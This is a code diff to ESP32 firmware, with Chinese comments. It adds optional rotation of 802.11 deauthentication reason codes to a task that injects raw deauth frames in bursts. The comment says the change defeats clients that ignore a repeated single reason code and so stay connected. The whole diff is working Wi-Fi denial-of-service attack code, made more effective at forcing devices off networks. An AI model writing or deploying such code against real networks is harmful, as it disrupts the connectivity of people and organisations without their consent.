@@ -138,6 +138,15 @@ static void deauth_task(void *arg)
 
     uint8_t frame[26];
     build_deauth(frame, s_bssid, s_client, sc.deauth_reason);
+    /*
+     * v0.16.0：reason 轮换（可选，默认关）。社区实现（如 esp32-c5-wifi-toolkit）
+     * 在一组帧里轮换 1/3/6/7/8 五个常用 reason，因为部分客户端/AP 只对特定
+     * reason 响应；单 reason 重复发送时某些设备会忽略后仍然保持连接。
+     * 默认仍用设置里的 deauth_reason（兼容旧行为），需要时用 set deauth_rot 1 打开。
+     */
+    static const uint8_t s_rot_reasons[] = {1, 3, 6, 7, 8};
+    const bool reason_rot = (sc.deauth_rot != 0);
+    uint8_t rot_idx = 0;
 
     const int64_t interval_us = (int64_t)interval * 1000LL;
     int64_t start_us = esp_timer_get_time();
@@ -161,6 +170,11 @@ static void deauth_task(void *arg)
         }
         int round_ok = 0;
         for (int i = 0; i < burst; i++) {
+            if (reason_rot) {
+                frame[24] = s_rot_reasons[rot_idx];
+                frame[25] = 0;
+                rot_idx = (uint8_t)((rot_idx + 1) % (sizeof(s_rot_reasons) / sizeof(s_rot_reasons[0])));
+            }
             err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), true);
             if (err == ESP_OK) {
                 ok++;
